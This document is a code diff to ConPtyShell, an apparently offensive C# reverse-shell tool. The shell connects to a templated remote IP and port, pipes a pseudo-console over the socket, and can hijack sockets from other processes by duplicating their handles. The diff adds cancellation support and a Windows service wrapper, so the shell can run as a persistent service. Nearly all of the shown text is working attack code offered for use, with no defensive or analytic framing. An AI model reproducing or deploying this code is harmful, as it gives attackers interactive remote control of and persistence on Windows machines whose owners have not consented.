@@ -8,7 +8,9 @@ using System.Net.NetworkInformation;
 using System.Runtime.InteropServices;
 using System.Diagnostics;
 using System.Collections.Generic;
-
+using System.Linq;
+using System.ServiceProcess;
+using System.Threading.Tasks;
 public class ConPtyShellException : Exception
 {
     private const string error_string = "[-] ConPtyShellException: ";
@@ -481,7 +483,7 @@ public static class SocketHijacking
                 closesocket(sock);
                 continue;
             }
-            // Console.WriteLine("debug: Socket handle 0x" + sock.ToString("X4") + " is in tcpstate " + sockInfo.State.ToString());
+            // Trace.WriteLine("debug: Socket handle 0x" + sock.ToString("X4") + " is in tcpstate " + sockInfo.State.ToString());
             // we need only active sockets, the remaing sockets are filtered out
             if (sockInfo.State == TcpState.SynReceived || sockInfo.State == TcpState.Established)
             {
@@ -500,7 +502,7 @@ public static class SocketHijacking
         foreach (SOCKET_BYTESIN sockBytesIn in socketsBytesIn)
         {
             socketsOut.Add(sockBytesIn.handle);
-            // Console.WriteLine("debug: Socket handle 0x" + sockBytesIn.handle.ToString("X4") + " total bytes received: " + sockBytesIn.BytesIn.ToString());
+            // Trace.WriteLine("debug: Socket handle 0x" + sockBytesIn.handle.ToString("X4") + " total bytes received: " + sockBytesIn.BytesIn.ToString());
         }
         return socketsOut;
     }
@@ -515,7 +517,7 @@ public static class SocketHijacking
         result = WSAIoctl1(socket, SIO_TCP_INFO, ref tcpInfoVersion, Marshal.SizeOf(tcpInfoVersion), tcpInfoPtr, tcpInfoSize, ref bytesReturned, IntPtr.Zero, IntPtr.Zero);
         if (result != 0)
         {
-            // Console.WriteLine("debug: WSAIoctl1 failed with return code " + result.ToString() + " and wsalasterror: " + WSAGetLastError().ToString());
+            // Trace.WriteLine("debug: WSAIoctl1 failed with return code " + result.ToString() + " and wsalasterror: " + WSAGetLastError().ToString());
             tcpInfoOut = new TCP_INFO_v0();
             return false;
         }
@@ -589,7 +591,7 @@ public static class SocketHijacking
         hTargetProcess = OpenProcess(PROCESS_DUP_HANDLE, false, targetProcess.Id);
         if (hTargetProcess == IntPtr.Zero)
         {
-            Console.WriteLine("Cannot open target process with pid " + targetProcess.Id.ToString() + " for DuplicateHandle access");
+            Trace.WriteLine("Cannot open target process with pid " + targetProcess.Id.ToString() + " for DuplicateHandle access");
             return socketsHandles;
         }
         ptrHandlesInfo = NtQuerySystemInformationDynamic(SystemHandleInformation, 0);
@@ -617,7 +619,7 @@ public static class SocketHijacking
             {
                 if (deadlockCheckHelperObj.CheckDeadlockDetected(dupHandle))
                 { // this will avoids deadlocks on special named pipe handles
-                    // Console.WriteLine("debug: Deadlock detected");
+                    // Trace.WriteLine("debug: Deadlock detected");
                     CloseHandle(dupHandle);
                     continue;
                 }
@@ -639,7 +641,7 @@ public static class SocketHijacking
                 if (objNameInfo.Name.Buffer != IntPtr.Zero && objNameInfo.Name.Length > 0)
                 {
                     strObjectName = Marshal.PtrToStringUni(objNameInfo.Name.Buffer, objNameInfo.Name.Length / 2);
-                    // Console.WriteLine("debug: file handle 0x" + dupHandle.ToString("X4") + " strObjectName = " + strObjectName);
+                    // Trace.WriteLine("debug: file handle 0x" + dupHandle.ToString("X4") + " strObjectName = " + strObjectName);
                     if (strObjectName == "\\Device\\Afd")
                         socketsHandles.Add(dupHandle);
                     else
@@ -677,7 +679,7 @@ public static class SocketHijacking
                 (sockaddrTargetProcess.sin_addr == sockaddrParentProcess.sin_addr && sockaddrTargetProcess.sin_port == sockaddrParentProcess.sin_port)
                )
             {
-                // Console.WriteLine("debug: found inherited socket! handle --> 0x" + parentSocketHandle.ToString("X4"));
+                // Trace.WriteLine("debug: found inherited socket! handle --> 0x" + parentSocketHandle.ToString("X4"));
                 inherited = true;
             }
             closesocket(parentSocketHandle);
@@ -694,7 +696,7 @@ public static class SocketHijacking
         ntStatus = NtCreateEvent(ref sockEvent, EVENT_ALL_ACCESS, IntPtr.Zero, SynchronizationEvent, false);
         if (ntStatus != NTSTATUS_SUCCESS)
         {
-            // Console.WriteLine("debug: NtCreateEvent failed with error code 0x" + ntStatus.ToString("X8")); ;
+            // Trace.WriteLine("debug: NtCreateEvent failed with error code 0x" + ntStatus.ToString("X8")); ;
             return ret;
         }
         IO_STATUS_BLOCK IOSB = new IO_STATUS_BLOCK();
@@ -709,7 +711,7 @@ public static class SocketHijacking
 
         if (ntStatus != NTSTATUS_SUCCESS)
         {
-            // Console.WriteLine("debug: NtDeviceIoControlFile failed with error code 0x" + ntStatus.ToString("X8")); ;
+            // Trace.WriteLine("debug: NtDeviceIoControlFile failed with error code 0x" + ntStatus.ToString("X8")); ;
             return ret;
         }
         if ((contextData.SharedData.CreationFlags & WSA_FLAG_OVERLAPPED) != 0) ret = true;
@@ -728,7 +730,7 @@ public static class SocketHijacking
                 // we prioritize the hijacking of Overlapped sockets
                 if (!IsSocketOverlapped(socketHandle))
                 {
-                    // Console.WriteLine("debug: Found a usable socket, but it has not been created with the flag WSA_FLAG_OVERLAPPED, skipping...");
+                    // Trace.WriteLine("debug: Found a usable socket, but it has not been created with the flag WSA_FLAG_OVERLAPPED, skipping...");
                     continue;
                 }
                 targetSocketHandle = socketHandle;
@@ -737,7 +739,7 @@ public static class SocketHijacking
             }
             // no Overlapped sockets found, expanding the scope by including also Non-Overlapped sockets
             if (targetSocketHandle == IntPtr.Zero) {
-                // Console.WriteLine("debug: No overlapped sockets found. Trying to return also non-overlapped sockets...");
+                // Trace.WriteLine("debug: No overlapped sockets found. Trying to return also non-overlapped sockets...");
                 foreach (IntPtr socketHandle in targetProcessSockets)
                 {
                     targetSocketHandle = socketHandle;
@@ -833,7 +835,9 @@ public static class ConPtyShell
     private const int STD_ERROR_HANDLE = -12;
     private const int WSAEWOULDBLOCK = 10035;
     private const int FD_READ = (1 << 0);
-
+    private const uint WAIT_OBJECT_0 = 0x00000000;
+    private const uint WAIT_TIMEOUT  = 0x00000102;
+    private const uint WAIT_FAILED   = 0xFFFFFFFF;
 
     [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
     private struct STARTUPINFOEX
@@ -1034,6 +1038,12 @@ public static class ConPtyShell
     [DllImport("ntdll.dll")]
     private static extern uint NtResumeProcess(IntPtr processHandle);
 
+    private static CancellationToken stop_request = CancellationToken.None;
+
+    public static void set_stop_request(CancellationToken token)
+    {
+        stop_request = token;
+    }
     private static void InitWSAThread()
     {
         WSAData data;
@@ -1214,7 +1224,7 @@ public static class ConPtyShell
             readSuccess = ReadFile(OutputPipeRead, bytesToWrite, (uint)bufferSize, out dwBytesRead, IntPtr.Zero);
             bytesSent = send(shellSocket, bytesToWrite, (int)dwBytesRead, 0);
         } while (bytesSent > 0 && readSuccess);
-        // Console.WriteLine("debug: bytesSent = " + bytesSent + " WSAGetLastError() = " + WSAGetLastError().ToString());
+        // Trace.WriteLine("debug: bytesSent = " + bytesSent + " WSAGetLastError() = " + WSAGetLastError().ToString());
     }
 
     private static void ThreadReadPipeWriteSocketNonOverlapped(object threadParams)
@@ -1230,11 +1240,11 @@ public static class ConPtyShell
         {
             byte[] bytesToWrite = new byte[bufferSize];
             readSuccess = ReadFile(OutputPipeRead, bytesToWrite, (uint)bufferSize, out dwBytesRead, IntPtr.Zero);
-            // Console.WriteLine("debug ThreadReadPipeWriteSocket ReadFile: dwBytesRead = " + dwBytesRead + " Marshal.GetLastWin32Error() " + Marshal.GetLastWin32Error());
+            // Trace.WriteLine("debug ThreadReadPipeWriteSocket ReadFile: dwBytesRead = " + dwBytesRead + " Marshal.GetLastWin32Error() " + Marshal.GetLastWin32Error());
             do
             {
                 bytesSent = send(shellSocket, bytesToWrite, (int)dwBytesRead, 0);
-                // Console.WriteLine("debug ThreadReadPipeWriteSocket send: bytesSent = " + bytesSent + " WSAGetLastError() = " + WSAGetLastError().ToString());
+                // Trace.WriteLine("debug ThreadReadPipeWriteSocket send: bytesSent = " + bytesSent + " WSAGetLastError() = " + WSAGetLastError().ToString());
             } while (WSAGetLastError() == WSAEWOULDBLOCK);
         } while (bytesSent > 0 && readSuccess);
     }
@@ -1269,7 +1279,7 @@ public static class ConPtyShell
             nBytesReceived = recv(shellSocket, bytesReceived, bufferSize, 0);
             writeSuccess = WriteFile(InputPipeWrite, bytesReceived, (uint)nBytesReceived, out bytesWritten, IntPtr.Zero);
         } while (nBytesReceived > 0 && writeSuccess);
-        //  Console.WriteLine("debug: nBytesReceived = " + nBytesReceived + " WSAGetLastError() = " + WSAGetLastError().ToString());
+        //  Trace.WriteLine("debug: nBytesReceived = " + nBytesReceived + " WSAGetLastError() = " + WSAGetLastError().ToString());
         TerminateProcess(hChildProcess, 0);
     }
 
@@ -1301,9 +1311,9 @@ public static class ConPtyShell
             }
             WSAResetEvent(wsaReadEvent);
             socketBlockingOperation = false;
-            // Console.WriteLine("debug: ThreadReadSocketWritePipe recv: nBytesReceived = " + nBytesReceived + " WSAGetLastError() = " + WSAGetLastError().ToString());
+            // Trace.WriteLine("debug: ThreadReadSocketWritePipe recv: nBytesReceived = " + nBytesReceived + " WSAGetLastError() = " + WSAGetLastError().ToString());
             writeSuccess = WriteFile(InputPipeWrite, bytesReceived, (uint)nBytesReceived, out bytesWritten, IntPtr.Zero);
-            // Console.WriteLine("debug ThreadReadSocketWritePipe WriteFile: bytesWritten = " + bytesWritten + " Marshal.GetLastWin32Error() = " + Marshal.GetLastWin32Error());
+            // Trace.WriteLine("debug ThreadReadSocketWritePipe WriteFile: bytesWritten = " + bytesWritten + " Marshal.GetLastWin32Error() = " + Marshal.GetLastWin32Error());
         } while (socketBlockingOperation || (nBytesReceived > 0 && writeSuccess));
         WSACloseEvent(wsaReadEvent);
         TerminateProcess(hChildProcess, 0);
@@ -1354,7 +1364,7 @@ public static class ConPtyShell
         InitWSAThread();
         if (conptyCompatible)
         {
-            Console.WriteLine("\r\nCreatePseudoConsole function found! Spawning a fully interactive shell\r\n");
+            Trace.WriteLine("\r\nCreatePseudoConsole function found! Spawning a fully interactive shell\r\n");
             if (upgradeShell)
             {
                 List<IntPtr> socketsHandles = new List<IntPtr>();
@@ -1411,7 +1421,7 @@ public static class ConPtyShell
                 newConsoleAllocated = true;
             }
             // debug code for checking handle duplication
-            // Console.WriteLine("debug: Creating pseudo console...");
+            // Trace.WriteLine("debug: Creating pseudo console...");
             // Thread.Sleep(180000);
             // return "";
             int pseudoConsoleCreationResult = CreatePseudoConsoleWithPipes(ref handlePseudoConsole, ref InputPipeRead, ref OutputPipeWrite, rows, cols);
@@ -1435,7 +1445,7 @@ public static class ConPtyShell
                 output += string.Format("{0}Could not connect to ip {1} on port {2}", errorString, remoteIp, remotePort.ToString());
                 return output;
             }
-            Console.WriteLine("\r\nCreatePseudoConsole function not found! Spawning a netcat-like interactive shell...\r\n");
+            Trace.WriteLine("\r\nCreatePseudoConsole function not found! Spawning a netcat-like interactive shell...\r\n");
             STARTUPINFO sInfo = new STARTUPINFO();
             sInfo.cb = Marshal.SizeOf(sInfo);
             sInfo.dwFlags |= (Int32)STARTF_USESTDHANDLES;
@@ -1459,7 +1469,13 @@ public static class ConPtyShell
         Thread thThreadReadPipeWriteSocket = StartThreadReadPipeWriteSocket(OutputPipeRead, shellSocket, IsSocketOverlapped);
         Thread thReadSocketWritePipe = StartThreadReadSocketWritePipe(InputPipeWrite, shellSocket, childProcessInfo.hProcess, IsSocketOverlapped);
         // wait for the child process until exit
-        WaitForSingleObject(childProcessInfo.hProcess, INFINITE);
+        while (!stop_request.IsCancellationRequested) {
+            uint result = WaitForSingleObject(childProcessInfo.hProcess, 2000);
+            if (result == WAIT_OBJECT_0)
+                break;
+            else if (result == WAIT_FAILED)
+                break;
+        }
         //cleanup everything
         thThreadReadPipeWriteSocket.Abort();
         thReadSocketWritePipe.Abort();
@@ -1545,15 +1561,19 @@ public static class ConPtyShellMainClass
         string RemoteIp = "{host_ip}";
         string RemotePort= "{host_port}";
         string Rows= "{stty_rows}";
-        string Col= "{stty_cols}";             
+        string Col= "{stty_cols}";   
+        Trace.WriteLine("Configured connection: " + RemoteIp + ":" + RemotePort);
+        if (args == null)
+            args = new string[0];
         if (args.Length == 0)
             args = new string [] { RemoteIp, RemotePort, Rows, Col };
-        Console.WriteLine("Initial args: " + string.Join(" ", args));
+        Trace.WriteLine("Initial args: " + string.Join(" ", args));
         string remoteIp = "";
         int remotePort = 0;
         bool upgradeShell = false;
         try
         {
+
             CheckArgs(args);
             if (args[0].Contains("upgrade"))
                 upgradeShell = true;
@@ -1569,7 +1589,7 @@ public static class ConPtyShellMainClass
         }
         catch (Exception e)
         {
-            Console.WriteLine("\n" + e.ToString() + "\n");
+            Trace.WriteLine("\n" + e.ToString() + "\n");
         }
         return output;
     }
@@ -1580,6 +1600,81 @@ public class Program
 {
     public static void Main(string[] args)
     {       
-        Console.Out.Write(ConPtyShellMainClass.ConPtyShellMain(args));
+        Trace.Listeners.Add(new ConsoleTraceListener());
+        if (args.Contains("--service")) {
+            string[] serviceArgs = args
+                .Where(a => !a.Equals("--service", StringComparison.OrdinalIgnoreCase))
+                .ToArray();
+            Trace.WriteLine("Running as service with args: " + string.Join(" ", serviceArgs));
+            ServiceBase.Run(new ConPtyShellService(serviceArgs));
+        }
+        else 
+        {
+            Trace.WriteLine("Running as console with args: " + string.Join(" ", args));
+            Console.Out.Write(ConPtyShellMainClass.ConPtyShellMain(args));
+        }
     }
+}
+
+public class ConPtyShellService : ServiceBase
+{
+    private CancellationTokenSource _cts;
+    private Task _workerTask;
+
+    private string[] _startupArgs;
+
+    public ConPtyShellService(string[] startupArgs)
+    {
+        _startupArgs = startupArgs;
+        this.ServiceName = "ConPtyShellService";
+        this.CanStop = true;
+        this.CanPauseAndContinue = false;
+        this.AutoLog = true; // Logs Start/Stop events to Windows Event Viewer
+    }
+
+    protected override void OnStart(string[] args)
+    {
+        _cts = new CancellationTokenSource();
+         string[] effectiveArgs = (args != null && args.Length > 0) ? args : _startupArgs;
+         if (effectiveArgs == null)
+         {
+             effectiveArgs = new string[0];
+         }
+        _workerTask = Task.Run(() => RunExistingLogic(_cts.Token, effectiveArgs));
+    }
+
+    protected override void OnStop()
+    {
+        _cts?.Cancel();
+        _workerTask?.Wait(TimeSpan.FromSeconds(10));
+    }
+
+    private void RunExistingLogic(CancellationToken token, string[] args)
+    {
+        try 
+        {
+            Trace.WriteLine("Starting ConPtyShell with args: " + string.Join(" ", args));
+            ConPtyShell.set_stop_request(token);
+            ConPtyShellMainClass.ConPtyShellMain(args);
+            Trace.WriteLine("ConPtyShell has exited.");
+            if (!token.IsCancellationRequested)
+            {
+                this.Stop();
+            }
+        }
+        catch (OperationCanceledException) when (token.IsCancellationRequested)
+        {
+            Trace.WriteLine("Operation was canceled.");
+        }
+        catch (Exception e)
+        {
+            Trace.WriteLine("\n" + e.ToString() + "\n");
+            this.ExitCode = 1; 
+            this.Stop();
+        }
+    }
+
+    // Optional helper so you can still debug in Visual Studio as a Console App
+    public void StartAsConsole(string[] args) => OnStart(args);
+    public void StopAsConsole() => OnStop();
 }
